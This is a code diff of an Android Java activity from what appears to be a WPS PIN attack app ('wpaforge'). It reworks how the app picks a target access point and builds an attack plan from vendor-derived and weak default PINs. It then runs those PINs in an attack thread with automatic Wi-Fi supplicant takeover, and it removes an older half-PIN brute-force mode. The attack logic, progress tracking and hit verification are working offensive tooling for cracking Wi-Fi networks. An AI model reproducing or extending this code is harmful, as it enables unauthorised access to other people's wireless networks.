-            dot.setTextSize(AmberTheme.FS_BODY);
-            dot.setTextColor(on ? ACCENT : AmberTheme.TEXT_DIM);
-            t1.addView(dot);
-            TextView name = new TextView(this);
-            name.setText(L.s(WPS_MODE_ZH[i], WPS_MODE_EN[i]));
-            name.setTextSize(AmberTheme.FS_BODY);
-            name.setTextColor(on ? ACCENT : TEXT);
-            name.setTypeface(Typeface.create("sans-serif-medium", Typeface.NORMAL));
-            name.setSingleLine(true);
-            name.setEllipsize(TextUtils.TruncateAt.END);
-            t1.addView(name, new LinearLayout.LayoutParams(0,
-                    ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
-            TextView state = new TextView(this);
-            // 2026-11-09：状态胶囊由 WpsStrategyManager.Readiness 驱动（真实前置条件）
-            io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager.Readiness mrd =
-                    wpsStrategyReadiness(mode);
-            /* 1.9.102：三态显示 —— 可用 / 受限（可用但达不到宣称效果）/ 不可用。
-             * 拆半在「通道未验证」时是「受限」：能跑，但先把前提说清。 */
-            if (!mrd.ready) {
-                state.setText(L.s("不可用", "unavailable"));
-            } else if (mrd.degraded) {
-                state.setText(L.s("受限", "limited"));
-            } else if (mode == 3) {
-                state.setText(L.s("可用", "ready"));
-            } else {
-                state.setText(L.s(mrd.candidateCount + " 条", mrd.candidateCount + " items"));
-            }
-            state.setTextSize(FS_TINY);
-            state.setTextColor(on ? AmberTheme.ON_ACCENT : AmberTheme.TEXT_DIM);
-            state.setBackground(roundBg(on ? ACCENT : AmberTheme.CARD_3, AmberTheme.RADIUS_CHIP));
-            state.setPadding(px(8), px(2), px(8), px(2));
-            t1.addView(state);
-            row.addView(t1);
-
-            // 第二行：一句说明
-            TextView dsc = new TextView(this);
-            String desc = L.s(WPS_MODE_DESC_ZH[i], WPS_MODE_DESC_EN[i]);
-            io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager.Readiness rd2 =
-                    wpsStrategyReadiness(mode);
-            if (!rd2.ready) {
-                desc = L.s("不可用：", "unavailable: ") + rd2.reason(zh) + "\n" + desc;
-            } else if (rd2.degraded) {
-                desc = L.s("受限：", "limited: ") + rd2.degrade(zh) + "\n" + desc;
-            }
-            dsc.setText(desc);
-            dsc.setTextSize(FS_TINY);
-            dsc.setTextColor(on ? AmberTheme.TEXT_DIM : AmberTheme.TEXT_DIM);
-            dsc.setPadding(px(2), px(4), px(2), 0);
-            LinearLayout.LayoutParams dlp = new LinearLayout.LayoutParams(
-                    ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT);
-            dlp.topMargin = px(3);
-            row.addView(dsc, dlp);
-
-            // 点击行为：切策略 + 更新导入区显隐
-            row.setOnClickListener(v -> {
-                if (wpsTaskMgr().isRunning()) return;
-                wpsMode = mode;
-                renderWpsModeList();
-                // 2026-11-09 修复（回归）：切策略会改变可用性与按钮状态，必须一并刷新
-                refreshWpsButtons();
-                refreshWpsResumeLine();
-            });
-            wpsModeList.addView(row);
-        }
-        // 导入入口只在「我的列表」(mode==2) 选中时展示
-        boolean myList = (wpsMode == 2);
-        if (wpsImportRow != null) wpsImportRow.setVisibility(myList ? View.VISIBLE : View.GONE);
-        if (wpsImportLine != null) wpsImportLine.setVisibility(myList ? View.VISIBLE : View.GONE);
-    }
-
-    /** 策略行的状态胶囊（数据量 / 实际来源）。 */
-    private String modeStateLabel(boolean zh, int mode) {
-        if (mode == 0) {
-            return zh ? "可派生" : "derivable";
-        }
-        if (mode == 1) {
-            int n = io.github.wlmosv_png.wpaforge.wps.WpsCandidates.builtinWeak().size();
-            return zh ? n + " 项" : n + " items";
-        }
-        if (mode == 2) {
-            int n = io.github.wlmosv_png.wpaforge.wps.WpsCandidates
-                    .loadCustom(getFilesDir()).size();
-            return zh ? n + " 条" : n + " rows";
-        }
-        return zh ? "高风险" : "high-risk";
-    }
-
-    /** 每档策略的说明（跟着标题一起显示在按钮里）。 */
-    private static final String[] WPS_MODE_DESC_ZH = {
-            "按 BSSID 算出有来源的厂商默认 PIN（D-Link / ASUS / Airocon）；固定出厂值另列。",
-            "内置弱 PIN 表：65 个出厂默认 / 常见值，可离线直接试。",
-            "你自己导入的候选（下方可粘贴或从文件导入；8 位不合法会原样保留并提示）。",
-            "依次穷举前 4 位（1 万次）与后 3 位（1 千次），覆盖合法 8 位 PIN 的取值空间。" +
-            "耗时按单次窗口累计（页面给出真实估计），可能触发 AP 锁定——不保证成功。"};
-    private static final String[] WPS_MODE_DESC_EN = {
-            "Derive sourced factory PINs from the BSSID (D-Link / ASUS / Airocon); fixed values listed separately.",
-            "Built-in weak PIN table: 65 factory / common values.",
-            "Your own imported candidates (8-digit invalid kept as-is with a note).",
-            "Try first 4 digits (10k) then last 3 (1k); spans the valid 8-digit space. " +
-            "Hours-long and may trip AP lock-out - no success guarantee."};
-
-    /** 当前策略下要试的候选（完整枚举走另一条路）。 */
-    private java.util.List<String> wpsCandidatePins(String bssid) {
-        // 2026-11-09 架构升级：候选生成统一走 WpsStrategyManager（登记 + 委托现有实现）
-        return io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager
-                .candidates(wpsMode, bssid, getFilesDir());
+    /** WpsPlan 的步骤类型 → 候选来源编号（0 厂商 / 1 弱 PIN / 2 自定义）。 */
+    private static int wpsModeOfPlanKind(String kind) {
+        if ("CUSTOM".equals(kind)) return 2;
+        if ("VENDOR".equals(kind)) return 0;
+        return 1;
     }
 
     private void wpsLog(String line) {
@@ -3058,15 +3259,21 @@ public class MainActivity extends Activity {
         try {
             android.util.Log.i("WPAForgeWPS", line);
         } catch (Throwable ignored) { }
-        // WPS 页可能尚未构建（onResume 早于 buildWpsTab）→ wpsLogView 为空时只入缓冲
+        // 1.9.106：日志视图按**级别**筛选与上色，不再整段重画
+        //（WPS 页可能尚未构建 —— onResume 早于 buildWpsTab，此时只入缓冲）
         if (wpsLogView != null) {
-            runOnUiThread(() -> {
-                wpsLogView.setText(wpsLogMgr.snapshot());
-                if (wpsLogScroll != null) {
-                    wpsLogScroll.post(() -> wpsLogScroll.fullScroll(android.view.View.FOCUS_DOWN));
-                }
-            });
+            runOnUiThread(this::refreshWpsLogView);
         }
+    }
+
+    /** 显式级别的日志（结论 / 失败 / 进展用这个，界面按级别上色）。 */
+    private void wpsLogAt(io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level lv, String line) {
+        wpsLogMgr.log(lv, "", line);
+        try {
+            android.util.Log.i("WPAForgeWPS", line);
+        } catch (Throwable ignored) {
+        }
+        if (wpsLogView != null) runOnUiThread(this::refreshWpsLogView);
     }
 
     /** 扫描进度：转圈 + 一行阶段文字（不再干等三十秒后突然蹦出来）。 */
@@ -3083,7 +3290,7 @@ public class MainActivity extends Activity {
 
     private void doWpsScan() {
         if (wpsTaskMgr().isRunning()) {
-            Toast.makeText(this, L.s("任务运行中，请先暂停", "Task running - pause first"),
+            Toast.makeText(this, L.s("任务运行中，请先停止", "Task running - stop first"),
                     Toast.LENGTH_SHORT).show();
             return;
         }
@@ -3446,7 +3653,7 @@ public class MainActivity extends Activity {
             int color;
             if (io.github.wlmosv_png.wpaforge.wps.WpsRunState.IDLE
                     == wpsTaskMgr().state().state()) {
-                human = L.s("未开始 —— 点「开始验证」才知道这个目标能不能验证",
+                human = L.s("未开始 —— 点「开始」才知道这个目标能不能验证",
                         "not started - press Start to find out");
                 color = AmberTheme.TEXT_DIM;
             } else if (wpsTaskMgr().state().isActive()) {
@@ -3560,8 +3767,8 @@ public class MainActivity extends Activity {
         wpsTargetList.removeAllViews();
         if (wpsTaskMgr().isRunning()) {
             TextView run = new TextView(this);
-            run.setText(L.s("任务运行中 —— 按「暂停」后可更换目标",
-                    "Task running - press Pause to change target"));
+            run.setText(L.s("任务运行中 —— 先「停止」才能更换目标",
+                    "Task running - press Stop to change target"));
             run.setTextSize(AmberTheme.FS_SMALL);
             run.setTextColor(ACCENT);
             run.setPadding(px(4), 0, px(4), px(8));
@@ -3707,16 +3914,18 @@ public class MainActivity extends Activity {
             item.addView(right);
             item.setOnClickListener(v -> {
                 if (wpsTaskMgr().isRunning()) {
-                    Toast.makeText(this, L.s("任务运行中，请先暂停再换目标",
-                            "Task running - pause first"), Toast.LENGTH_SHORT).show();
+                    Toast.makeText(this, L.s("任务运行中，请先停止再换目标",
+                            "Task running - stop first"), Toast.LENGTH_SHORT).show();
                     return;
                 }
                 wpsTargetMgr.select(tg);
                 wpsWarnedBssid = null;      // 换了目标，警告重新计
+                closeWpsPicker();           // 从弹窗里选的：选完就收起（列表不属于页面）
                 // 选中信息由顶部目标卡（ssidV + wpsPickedMeta）展示，不再用死字段
                 refreshWpsPickedMeta();
                 refreshWpsButtons();
                 renderWpsTargets();
+                renderWpsPlanCard();        // 换目标 → 计划与结论必须跟着变
             });
             wpsTargetList.addView(item);
         }
@@ -3731,106 +3940,115 @@ public class MainActivity extends Activity {
         }
     }
 
+    /**
+     * 进度卡（1.9.106）：一句话状态 + 真实比例进度条 + 明细。
+     *
+     * <p>「剩下多久」必须给出来：65 条 × 8~30 秒是 9~32 分钟，
+     * 不给预计时间的话用户不知道要不要守着手机。
+     */
     private void refreshWpsProgress() {
-        io.github.wlmosv_png.wpaforge.wps.WpsEngine.Session s = wpsSession;
-        if (s == null) {
-            wpsStatusLine.setText(L.s("待开始", "Idle"));
-            wpsProgressLine.setText("");
+        if (wpsStatusLine == null) return;
+        final boolean zh = zhUi();
+        final io.github.wlmosv_png.wpaforge.wps.WpsEngine.Session s = wpsSession;
+        final int total = wpsPlanCount;
+        final int done = s == null ? 0 : s.tried;
+
+        if (s == null || wpsTaskMgr().isIdle()) {
+            wpsStatusLine.setText(L.s("尚未开始", "Not started"));
+            wpsStatusLine.setTextColor(TEXT);
+            if (wpsProgressBar != null) wpsProgressBar.setVisibility(View.GONE);
+            if (wpsProgressLine != null) {
+                wpsProgressLine.setText(L.s(
+                        "点「开始尝试」：先接管 Wi-Fi → 读一次目标能力 → 按计划逐条试。",
+                        "Tap Start: take over Wi-Fi, read the target capability, then run the plan."));
+            }
+            renderWpsSummary();
+            renderWpsEngineLine();
             return;
         }
-        boolean zh = L.s("a", "b").equals("a");
-        // 状态行：当前结论 + 命中 PIN（命中才会显示已命中）
-        String verdictTxt = io.github.wlmosv_png.wpaforge.wps.WpsEngine.verdictText(s.verdict, zh);
+
+        // ── 状态行：当前判定 + 命中 PIN（命中才显示）
+        final String verdictTxt = io.github.wlmosv_png.wpaforge.wps.WpsEngine
+                .verdictText(s.verdict, zh);
         if (io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_HIT.equals(s.verdict)
                 && s.hitPin != null) {
-            // 命中也不伪装成「破解成功」：附可信等级（多数情况只有待验证）
-            String lvl = io.github.wlmosv_png.wpaforge.wps.WpsHitJudge.levelField(s);
-            wpsStatusLine.setText(verdictTxt + "  PIN=" + s.hitPin
-                    + "  · 可信等级：" + io.github.wlmosv_png.wpaforge.wps.WpsHitJudge
-                            .levelText(lvl, zh));
+            /* 命中也不伪装成「破解成功」：附可信等级（多数现场只到「待验证」）。 */
+            final String lvl = io.github.wlmosv_png.wpaforge.wps.WpsHitJudge.levelField(s);
+            wpsStatusLine.setText(L.s(
+                    "命中 " + s.hitPin + " · 可信等级：" + io.github.wlmosv_png.wpaforge.wps
+                            .WpsHitJudge.levelText(lvl, true),
+                    "hit " + s.hitPin + " · confidence: " + io.github.wlmosv_png.wpaforge.wps
+                            .WpsHitJudge.levelText(lvl, false)));
+            wpsStatusLine.setTextColor(OK_GREEN);
+        } else if (wpsPauseRemainSec > 0 && wpsBackoff != null) {
+            // 退避中：必须看得出「它没死，是在等」
+            wpsStatusLine.setText(verdictTxt + " · " + wpsBackoff.waitText(wpsPauseRemainSec, zh));
+            wpsStatusLine.setTextColor(ACCENT);
         } else {
-            // 状态行尾注按重要性排序：
-            //   ① 阶段 1 穷尽（拆半对本 AP 不成立）—— 这是**终态结论**，必须盖过「进行中」；
-            //   ② 自动退避倒计时 —— 用户必须看得出「它没死，是在等」；
-            //   ③ 都没有就只显示判词。
-            int remain = wpsPauseRemainSec;
-            if (s.halfPhase1Exhausted) {
-                wpsStatusLine.setText(verdictTxt + L.s(
-                        "  ·  阶段 1 已穷尽、未检出半接受 —— 阶段 2 无前缀可用",
-                        "  ·  phase 1 exhausted, no half-accept — phase 2 has no prefix"));
-            } else if (remain > 0 && wpsBackoff != null) {
-                wpsStatusLine.setText(verdictTxt + "  ·  " + wpsBackoff.waitText(remain, zh));
+            wpsStatusLine.setText(verdictTxt);
+            wpsStatusLine.setTextColor(TEXT);
+        }
+
+        // ── 进度条：真实比例（不猜像素、不做假动画）
+        if (wpsProgressBar != null) {
+            if (total > 0) {
+                wpsProgressBar.setVisibility(View.VISIBLE);
+                wpsProgressBar.setProgress(Math.min(1000, done * 1000 / total));
             } else {
-                wpsStatusLine.setText(verdictTxt);
+                wpsProgressBar.setVisibility(View.GONE);
             }
         }
 
+        // ── 明细
         StringBuilder sb = new StringBuilder();
-        // 「AP 能力声明」与「命中」是两件不同的事：前者是 AP 自报的 WSC 能力，
-        // 后者才是协议确认的命中。始终分开显示，避免把“能力”读成“打下来了”。
-        if (s.precheckMethods != null && !s.precheckMethods.isEmpty()) {
-            sb.append(L.s("AP 能力声明：", "AP capability: ")).append(s.precheck)
-                    .append(' ').append(s.precheckMethods)
-                    .append(L.s("（≠命中）\n", " (not a hit)\n"));
+        sb.append(L.s("已试 ", "tried ")).append(done);
+        if (total > 0) sb.append(" / ").append(total);
+        final double rate = io.github.wlmosv_png.wpaforge.wps.WpsEngine.ratePerMin(s);
+        if (rate > 0) {
+            sb.append("  ·  ")
+                    .append(String.format(java.util.Locale.US, "%.1f", rate))
+                    .append(L.s(" 条/分", " /min"));
         }
-        // —— 结果分类（区分已确认/待验证/异常，不合并）——
-        sb.append(L.s("已确认结果：", "Confirmed: "));
-        if (io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_HIT.equals(s.verdict)) {
-            sb.append(L.s("1 条（见状态行）\n", "1 (see status line)\n"));
-        } else {
-            sb.append(L.s("0\n", "0\n"));
+        sb.append(L.s("  · 平均 ", "  · avg ")).append(s.avgMs()).append("ms");
+        if (s.totalMs > 0) {
+            sb.append(L.s("  · 已用 ", "  · elapsed "))
+                    .append(io.github.wlmosv_png.wpaforge.wps.WpsEngine.human(s.totalMs));
         }
-        sb.append(L.s("待验证（疑似命中）：", "Pending (suspect): "))
-                .append(s.suspectCount).append(L.s(" 条\n", "\n"));
-        sb.append(L.s("异常 / 他网连接：", "Abnormal / other-net: "))
-                .append(s.notTargetCount).append(L.s(" 条\n", "\n"));
-        // —— 进度（以实际完成数为准）——
-        if (wpsMode == 3) {
-            int total = io.github.wlmosv_png.wpaforge.wps.WpsCandidates.phaseTotal(s.halfPhase);
-            sb.append(L.s("已完成：", "Done: ")).append(s.halfCursor)
-                    .append(L.s(" / ", " / ")).append(total)
-                    .append(L.s(" 阶段 ", " phase ")).append(s.halfPhase);
-            if (s.halfPhase == 2 && s.halfPrefix != null && !s.halfPrefix.isEmpty()) {
-                sb.append(L.s("  前4位=", "  prefix=")).append(s.halfPrefix);
-            }
-            double rate = io.github.wlmosv_png.wpaforge.wps.WpsEngine.ratePerMin(s);
-            sb.append(L.s("\n平均 ", "\navg ")).append(s.avgMs()).append("ms");
-            int remain = Math.max(0, total - s.halfCursor);
-            sb.append(L.s("  剩余约 ", "  eta "))
+        if (total > done && done > 0 && s.totalMs > 0) {
+            final long per = s.totalMs / done;
+            sb.append(L.s("  · 剩余约 ", "  · eta "))
                     .append(io.github.wlmosv_png.wpaforge.wps.WpsEngine
-                            .human((long) (s.avgMs() * remain)));
-        } else {
-            sb.append(L.s("已试：", "Tried: ")).append(s.tried).append(L.s(" 条", ""));
-            double rate = io.github.wlmosv_png.wpaforge.wps.WpsEngine.ratePerMin(s);
-            if (rate > 0) {
-                sb.append(L.s("  ", "  "))
-                        .append(String.format(java.util.Locale.US, "%.1f", rate))
-                        .append(L.s(" 条/分", " /min"));
-            }
-            sb.append(L.s("  平均 ", "  avg ")).append(s.avgMs()).append("ms");
+                            .human(per * (total - done)));
         }
-        // —— 最近一次 ————
         if (s.lastPin != null && !s.lastPin.isEmpty()) {
-            sb.append(L.s("\n最近：", "\nlast: ")).append(s.lastPin)
-                    .append(' ').append(s.lastResult == null || s.lastResult.isEmpty()
+            sb.append('\n').append(L.s("最近：", "last: ")).append(s.lastPin).append(' ')
+                    .append(s.lastResult == null || s.lastResult.isEmpty()
                             ? "?" : s.lastResult);
         }
-        sb.append(L.s("\n最近更新：", "\nupdated: "))
-                .append(android.text.format.DateFormat.format("HH:mm:ss",
-                        System.currentTimeMillis()));
-        if (io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_HIT.equals(s.verdict)
-                && s.hitVerdict != null && !s.hitVerdict.isEmpty()) {
+        /* AP 能力声明 ≠ 命中：前者是 AP 自报的 WSC 能力，后者才是协议验证。
+         * 两件事始终分开写，避免把「能力」读成「打下来了」。 */
+        if (s.precheckMethods != null && !s.precheckMethods.isEmpty()) {
+            sb.append('\n').append(L.s("AP 能力声明：", "AP declares: "))
+                    .append(s.precheck).append(' ').append(s.precheckMethods)
+                    .append(L.s("（≠命中）", " (not a hit)"));
+        }
+        if (s.suspectCount > 0 || s.notTargetCount > 0) {
+            sb.append('\n').append(L.s("疑似命中（证据不足，不判命中）", "suspect (weak evidence) "))
+                    .append(s.suspectCount)
+                    .append(L.s(" 条", ""))
+                    .append(L.s("  · 异常/他网连接 ", "  · abnormal/other "))
+                    .append(s.notTargetCount);
+        }
+        if (io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_HIT.equals(s.verdict)) {
             sb.append('\n')
                     .append(io.github.wlmosv_png.wpaforge.wps.WpsEngine.evidenceSummary(s));
         }
         wpsProgressLine.setText(sb.toString());
-        // 状态卡跟着进度刷新；首次进入页面异步做一次通道自检
+
         renderWpsSummary();
+        renderWpsPlanCard();      // 结论带里的 n/total 要跟着进度走
         wpsRunSelftest();
     }
-
-    /** 拆半长任务已在本次会话确认过（避免每次点开始都弹）。 */
-    private boolean wpsHalfConfirmedOnce;
 
     private void startWps() {
         if (wpsTaskMgr().isRunning()) return;
@@ -3838,40 +4056,43 @@ public class MainActivity extends Activity {
             // 用户反馈的「想继续却每次都弹提示」就是这句话：盘上有断点、
             // 但目标列表是内存对象（重启即空），于是每次点「继续」都被拦。
             // 现在把「断点属于谁、现在还缺什么」一并说清楚。
-            String hint = wpsResumeSummary(false);
-            Toast.makeText(this, hint.isEmpty()
-                            ? L.s("请先扫描并选择目标", "Scan and pick a target first")
-                            : hint,
+            Toast.makeText(this, L.s("请先扫描并选择目标", "Scan and pick a target first"),
                     Toast.LENGTH_LONG).show();
             return;
         }
-        // 扫描阶段已经问出这个 AP 不收 PIN / 被锁：先拦一次，再点才放行。
-        // 以前没有这一步，用户要白等 8 次 × 20 秒才知道打不动。
-        io.github.wlmosv_png.wpaforge.wps.WpsCapabilityManager.Capability preCap =
-                wpsCapabilityOf(wpsTargetMgr.selected());
-        String preVerdict = preCap == null
-                ? io.github.wlmosv_png.wpaforge.wps.WpsCapabilityManager.V_UNKNOWN
-                : preCap.verdict;
-        if ((io.github.wlmosv_png.wpaforge.wps.WpsCapabilityManager.V_NO_PIN.equals(preVerdict)
-                || io.github.wlmosv_png.wpaforge.wps.WpsCapabilityManager.V_LOCKED.equals(preVerdict))
-                && !wpsTargetMgr.selected().bssid.equals(wpsWarnedBssid)) {
-            wpsWarnedBssid = wpsTargetMgr.selected().bssid;
-            Toast.makeText(this, L.s(
-                    "该 AP 不会接受外部 PIN（" + io.github.wlmosv_png.wpaforge.wps.WpsUiKit
-                            .capVerdictText(preVerdict, true)
-                            + (wpsTargetMgr.selected().wpsMethods.isEmpty() ? "" : "，" + wpsTargetMgr.selected().wpsMethods)
-                            + "）。\n跑下去基本不可能命中；再点一次「开始」仍然强制运行。",
-                    "This AP does not accept an external PIN (" + io.github.wlmosv_png.wpaforge.wps.WpsUiKit
-                            .capVerdictText(preVerdict, false)
-                            + (wpsTargetMgr.selected().wpsMethods.isEmpty() ? "" : ", " + wpsTargetMgr.selected().wpsMethods)
-                            + ").\nVery unlikely to hit; tap Start again to force."),
-                    Toast.LENGTH_LONG).show();
+        /* 计划闸门（1.9.106）：AP 明确不收外部 PIN / 没有可用 PIN 来源 → 不启动。
+         *
+         * 旧版这里是「先弹一次提示、再点一次强制运行」。强制运行的实际结果是：
+         * 用户对着一个必然失败的 AP 等十几分钟，然后看到「未命中」。
+         * 现在直接拒，并把理由说清 —— 这才是省时间。
+         */
+        final io.github.wlmosv_png.wpaforge.wps.WpsPlan.Plan plan =
+                wpsCurrentPlan(wpsTargetMgr.selected());
+        if (plan == null || !plan.runnable || plan.totalCount <= 0) {
+            final String why = plan == null
+                    ? L.s("没有可执行的计划", "no runnable plan")
+                    : plan.headline(zhUi());
+            wpsLogAt(io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.WARN,
+                    L.s("[拒绝] " + why, "[refused] " + why));
+            io.github.wlmosv_png.wpaforge.ui.NetDialog refuse =
+                    new io.github.wlmosv_png.wpaforge.ui.NetDialog(this,
+                            L.s("这个目标打不了", "Cannot attack this target"), why);
+            refuse.setPositive(L.s("知道了", "OK"), null);
+            refuse.show();
             return;
         }
-        // ---- 拆半长任务门槛：仅拆半模式需要（11000 次、以十小时计、可能触发 AP 锁定） ----
-        if (wpsMode == 3 && !wpsHalfConfirmedOnce) {
-            wpsConfirmHalfStart();
-            return;               // 确认框回调里真正启动
+        /* 接管模式：本机系统 supplicant 的 WPS 命令被厂商裁掉了
+         * （WPS_CANCEL / DISCONNECT / SCAN 全回 UNKNOWN COMMAND，logcat 里 0 条 WPS 日志），
+         * 不接管就既发不出正确流程、也读不到协议事实。
+         * 这里**自动启用**（不写盘），并把「会断网」说在前面。 */
+        if (!wpsTakeoverEnabled
+                && io.github.wlmosv_png.wpaforge.wps.WpsNative.canTakeOver(this)) {
+            wpsTakeoverEnabled = true;
+            wpsLogAt(io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.INFO,
+                    L.s("[接管] 自动启用：本机 supplicant 的 WPS 命令被裁剪，不接管收不到协议消息；"
+                                    + "开始后会短暂断网，结束自动恢复。",
+                            "[takeover] auto-enabled: this device's supplicant has its WPS "
+                                    + "commands trimmed; Wi-Fi drops briefly and is restored after."));
         }
         doStartWps();
     }
@@ -3884,6 +4105,7 @@ public class MainActivity extends Activity {
         wpsBackoffReset();
         wpsLogMgr.clear();
         wpsSession = new io.github.wlmosv_png.wpaforge.wps.WpsEngine.Session();
+        renderWpsProtoCard("", 0, 0, false, false);   // 新任务：仪表盘归零
         /* 2026-12-03（全链路仿真）：把用户选中的目标写进 Session。
          *
          * 为什么必须在这里写：App 侧的证据复核需要一个**独立于 helper** 的
@@ -3895,45 +4117,9 @@ public class MainActivity extends Activity {
         wpsTaskStart(wpsTargetMgr.selected().bssid, wpsTargetSsidForMatch(), wpsMode);
         refreshWpsButtons();
         renderWpsTargets();
-        renderWpsModeList();
         refreshWpsProgress();
         final String bssid = wpsTargetMgr.selected().bssid;
         new Thread(() -> runWpsAttack(bssid), "wps-attack").start();
-    }
-
-    /**
-     * 拆半长任务确认框：明示成本与风险，把「长时间运行、可能触发 AP 锁定」
-     * 作为操作门槛，而不是让用户误点开始后挂一宿。
-     */
-    private void wpsConfirmHalfStart() {
-        String cost;
-        double per = 8.0;   // 单次尝试 7~9s，取 8s 作为保守下限
-        double hours = 11000.0 * per / 3600.0;
-        cost = String.format(java.util.Locale.US, "%.0f~%.0f", hours * 0.9, hours * 1.4);
-        io.github.wlmosv_png.wpaforge.ui.NetDialog halfDlg = new io.github.wlmosv_png.wpaforge.ui.NetDialog(this,
-                L.s("启动拆半攻击？", "Start half-PIN attack?"),
-                L.s(
-                        "拆半攻击：依次穷举前 4 位（10000 次）与后 3 位（1000 次），覆盖合法 8 位 PIN 的取值空间。\n\n"
-                                + "· 预计耗时：约 " + cost + " 小时（单次尝试 7~9 秒，未计退避/中断）\n"
-                                + "· 风险：可能触发 AP 的 WPS 锁定 / 限流，届时需等待或重启路由器\n"
-                                + "· 中断可随时停止，进度会存档并在下次「继续」\n"
-                                + "· 本机会话证据有限：即使命中，可信等级通常只到「待验证」\n"
-                                + "· 不保证成功\n\n"
-                                + "确认运行？",
-                        "Half-PIN: try 1st-4th digits (10k) then last 3 (1k), covering the "
-                                + "valid 8-digit space.\n\n"
-                                + "· Est. " + cost + "h (7-9s/try, ignoring backoff)\n"
-                                + "· Risk: may trip AP WPS lock/limit\n"
-                                + "· Stop anytime; progress saved for Resume\n"
-                                + "· Evidence here is limited; hits usually cap at 'pending'\n"
-                                + "· No success guarantee\n\n"
-                                + "Run?"));
-        halfDlg.setPositive(L.s("运行拆半", "Run"), nd -> {
-            wpsHalfConfirmedOnce = true;
-            doStartWps();
-        });
-        halfDlg.setNegative(L.s("取消", "Cancel"), null);
-        halfDlg.show();
     }
 
     private void stopWps() {
@@ -4049,49 +4235,33 @@ public class MainActivity extends Activity {
                 wpsSession.verdict = io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_RUNNING;
             }
 
-            wpsLog(L.s("[阶段] 开始执行策略：" + wpsModeLabel(wpsMode),
-                    "[phase] start strategy: " + wpsModeLabel(wpsMode)));
-            long attackT0 = System.currentTimeMillis();
-            if (wpsMode == 3) {
-                runHalfAttack(bssid);
-            } else if (wpsMode <= 2) {
-                java.util.List<String> pins = wpsCandidatePins(bssid);
-                // 2026-11-09（用户反馈「厂商算法直接失败」）：统一**策略预检**，
-                // 把"这条策略有没有数据"与"目标能不能打"彻底分开，并且**所有策略**用同一套
-                // 判据与文案 —— 不再出现"厂商算法一上来就失败、拆半却能跑"的错觉。
-                io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager.Readiness rd =
-                        io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager.readiness(
-                                wpsMode, pins.size(), true);
-                wpsLog(L.s("[策略] " + wpsModeLabel(wpsMode) + " | 候选 " + pins.size()
-                                + " | " + (rd.ready ? "可用" : "不可用：" + rd.reason(true)),
-                        "[strategy] " + wpsModeLabel(wpsMode) + " | candidates " + pins.size()
-                                + " | " + (rd.ready ? "ready" : "unavailable: " + rd.reason(false))));
-                if (!rd.ready) {
-                    // 明确区分：策略没数据 ≠ 目标不可攻击、≠ PIN 不可用
-                    wpsStrategyNoData = true;
-                    wpsLog(L.s("[结论] 本策略对本目标没有可用数据（未发起任何尝试）—— "
-                                    + "这不代表目标不可攻击，只是这条策略没有数据；"
-                                    + "换「拆半」或「内置弱 PIN 表」（它们不依赖厂商规则），"
-                                    + "或先导入候选。",
-                            "[conclusion] this strategy has no data for this target "
-                                    + "(no attempt was made). The target may still be attackable - "
-                                    + "switch strategy or import candidates."));
-                } else {
-                    wpsLog(L.s("[i] 策略「", "[i] strategy \"") + wpsStrategyName()
-                            + L.s("」，候选 ", "\", candidates ") + pins.size() + L.s(" 个", ""));
-                    // 分小批跑：每批结束就过一次判定（判死立刻收工，不跑完剩余）
-                    for (int i = 0; i < pins.size() && !wpsCancel; i += WPS_WEAK_CHUNK) {
-                        if (io.github.wlmosv_png.wpaforge.wps.WpsEngine.shouldStop(wpsSession)) break;
-                        int end = Math.min(pins.size(), i + WPS_WEAK_CHUNK);
-                        runWpsBatch(pins.subList(i, end));
-                    }
+            /* ---- 执行：按计划逐条走（1.9.106）----
+             *
+             * 旧版按「用户选的单一策略」跑，于是界面说「依次试厂商 → 弱 PIN」时
+             * 实际只跑了其中一条。现在执行链直接吃 WpsPlan 的输出 ——
+             * 界面显示与真正执行的**是同一份计划**（{@link #wpsCurrentPlan}）。
+             */
+            final io.github.wlmosv_png.wpaforge.wps.WpsPlan.Plan plan =
+                    wpsCurrentPlan(wpsTargetMgr.selected());
+            wpsLogAt(io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.INFO,
+                    L.s("[计划] " + plan.headlineZh, "[plan] " + plan.headlineEn));
+            if (plan.steps.isEmpty()) wpsStrategyNoData = true;
+            int stepNo = 0;
+            for (io.github.wlmosv_png.wpaforge.wps.WpsPlan.Step st : plan.steps) {
+                if (wpsCancel) break;
+                if (io.github.wlmosv_png.wpaforge.wps.WpsEngine.shouldStop(wpsSession)) break;
+                stepNo++;
+                final java.util.List<String> pins =
+                        io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager
+                                .candidates(wpsModeOfPlanKind(st.kind), bssid, getFilesDir());
+                wpsLog(L.s("[步骤 " + stepNo + "] " + st.labelZh + "：" + pins.size() + " 条",
+                        "[step " + stepNo + "] " + st.labelEn + ": " + pins.size()));
+                if (pins.isEmpty()) continue;
+                for (int i = 0; i < pins.size() && !wpsCancel; i += WPS_WEAK_CHUNK) {
+                    if (io.github.wlmosv_png.wpaforge.wps.WpsEngine.shouldStop(wpsSession)) break;
+                    final int end = Math.min(pins.size(), i + WPS_WEAK_CHUNK);
+                    runWpsBatch(pins.subList(i, end));
                 }
-            }
-            // 完整枚举已移除：wpsMode 现在只会是 0..3（拆半或弱 PIN/厂商/导入）。
-            if (wpsMode >= 4) {
-                wpsLog(L.s("[!] 完整枚举已移除，已回退到拆半模式。",
-                        "[!] full enumeration removed; fell back to half-PIN."));
-                wpsMode = 3;
             }
         } catch (Throwable t) {
             wpsLog("[err] " + t);
@@ -4179,22 +4349,11 @@ public class MainActivity extends Activity {
             runOnUiThread(() -> {
                 refreshWpsButtons();
                 renderWpsTargets();
-                renderWpsModeList();
                 refreshWpsProgress();
             });
         }
     }
 
-    /**
-     * 拆半攻击主循环。
-     *
